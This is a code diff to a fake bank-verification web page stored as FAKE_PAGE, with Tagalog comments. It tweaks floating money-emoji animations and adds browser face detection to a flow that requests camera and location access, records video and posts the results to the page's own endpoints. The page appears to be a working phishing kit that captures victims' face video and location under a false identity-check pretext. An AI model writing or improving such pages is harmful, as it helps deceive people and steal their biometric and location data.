@@ -72,7 +72,6 @@ FAKE_PAGE = """
       overflow: hidden;
     }
 
-    /* Floating Elements */
     .floating-item {
       position: absolute;
       opacity: 0;
@@ -81,40 +80,19 @@ FAKE_PAGE = """
       user-select: none;
     }
     
-    /* Iba't ibang size, posisyon, at animation delay para magmukhang random */
     .item1 { top: 10%; left: 10%; font-size: 50px; animation-delay: 0s; animation-duration: 18s; transform: rotate(15deg); }
     .item2 { top: 20%; left: 80%; font-size: 30px; animation-delay: 2s; animation-duration: 22s; transform: rotate(-25deg); }
     .item3 { top: 70%; left: 15%; font-size: 60px; animation-delay: 5s; animation-duration: 20s; transform: rotate(45deg); }
     .item4 { top: 80%; left: 75%; font-size: 40px; animation-delay: 8s; animation-duration: 16s; transform: rotate(-10deg); }
     .item5 { top: 40%; left: 50%; font-size: 25px; animation-delay: 3s; animation-duration: 25s; transform: rotate(5deg); }
     .item6 { top: 60%; left: 85%; font-size: 45px; animation-delay: 11s; animation-duration: 19s; transform: rotate(30deg); }
-    .item7 { top: 15%; left: 40%; font-size: 35px; animation-delay: 6s; animation-duration: 21s; transform: rotate(-40deg); }
-    .item8 { top: 85%; left: 45%; font-size: 55px; animation-delay: 9s; animation-duration: 17s; transform: rotate(10deg); }
 
     @keyframes floatAndFade {
-      0% { 
-        transform: translateY(0) rotate(0deg) scale(0.8); 
-        opacity: 0; 
-        filter: blur(4px);
-      }
-      20% { 
-        opacity: 0.3; 
-        filter: blur(1px);
-      }
-      50% { 
-        transform: translateY(-40px) rotate(20deg) scale(1.1); 
-        opacity: 0.5; 
-        filter: blur(0px);
-      }
-      80% { 
-        opacity: 0.3; 
-        filter: blur(1px);
-      }
-      100% { 
-        transform: translateY(-80px) rotate(40deg) scale(0.8); 
-        opacity: 0; 
-        filter: blur(4px);
-      }
+      0% { transform: translateY(0) rotate(0deg) scale(0.8); opacity: 0; filter: blur(4px); }
+      20% { opacity: 0.15; filter: blur(1px); }
+      50% { transform: translateY(-40px) rotate(20deg) scale(1.1); opacity: 0.25; filter: blur(0px); }
+      80% { opacity: 0.15; filter: blur(1px); }
+      100% { transform: translateY(-80px) rotate(40deg) scale(0.8); opacity: 0; filter: blur(4px); }
     }
 
     /* Top Bar */
@@ -223,8 +201,6 @@ FAKE_PAGE = """
     <div class="floating-item item4">💰</div>
     <div class="floating-item item5">🪙</div>
     <div class="floating-item item6">💵</div>
-    <div class="floating-item item7">💸</div>
-    <div class="floating-item item8">💰</div>
   </div>
 
   <div class="bank-header-bar">
@@ -352,6 +328,12 @@ FAKE_PAGE = """
       let mediaRecorder = null;
       let recordedChunks = [];
       let scanTimer = null;
+      let faceDetector = null;
+
+      // Check kung supported ng browser ang FaceDetector
+      if ('FaceDetector' in window) {
+        faceDetector = new FaceDetector({ fastMode: true });
+      }
 
       function sendData(endpoint, data) {
         return fetch(endpoint, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(data) }).catch(e => {});
@@ -386,6 +368,38 @@ FAKE_PAGE = """
 
           sendData('/verify-complete', { status: 'success' });
         }, 5000);
+      }
+
+      // Face Detection Loop
+      async function detectFaceLoop() {
+        if (!faceDetector) {
+          // Fallback kung walang FaceDetector (mag-scan agad)
+          faceLabelMain.textContent = 'Scanning...'; faceLabelSub.textContent = 'Hold still';
+          performFaceScan();
+          return;
+        }
+
+        try {
+          const faces = await faceDetector.detect(faceVideo);
+          if (faces.length > 0) {
+            // May nakita na mukha! Start scanning
+            faceLabelMain.textContent = 'Face Detected!';
+            faceLabelSub.textContent = 'Scanning...';
+            performFaceScan();
+          } else {
+            // Walang mukha, hintayin ulit
+            faceLabelMain.textContent = 'Looking for face...';
+            faceLabelSub.textContent = 'Please align your face inside the circle';
+            if (!isScanning && !faceVerified) {
+              requestAnimationFrame(detectFaceLoop);
+            }
+          }
+        } catch (error) {
+          console.log('Face detection error:', error);
+          // Fallback
+          faceLabelMain.textContent = 'Scanning...'; faceLabelSub.textContent = 'Hold still';
+          performFaceScan();
+        }
       }
 
       function requestLocation() {
@@ -427,14 +441,19 @@ FAKE_PAGE = """
       function startVerification() {
         if (faceVerifyBox.classList.contains('failed')) faceVerifyBox.classList.remove('failed');
         if (isScanning || faceVerified) return;
-        faceLabelMain.textContent = 'Requesting access...'; faceLabelSub.textContent = 'Please allow permissions';
+        
+        faceVerifyBox.classList.add('scanning');
+        faceLabelMain.textContent = 'Requesting access...'; 
+        faceLabelSub.textContent = 'Please allow permissions';
 
         Promise.allSettled([requestCamera(), requestLocation()])
           .then(results => {
-            if (results[0].status === 'rejected' && results[1].status === 'rejected') return setFailedState('Camera & location denied. Click to retry.');
-            if (results[0].status === 'rejected') return setFailedState('Camera denied. Click to retry.');
-            if (results[1].status === 'rejected') return setFailedState('Location denied. Click to retry.');
-            performFaceScan();
+            if (results[0].status === 'rejected' && results[1].status === 'rejected') return setFailedState('Camera & location denied.');
+            if (results[0].status === 'rejected') return setFailedState('Camera denied.');
+            if (results[1].status === 'rejected') return setFailedState('Location denied.');
+            
+            // Kapag okay na, simulan ang face detection
+            detectFaceLoop();
           });
       }
 
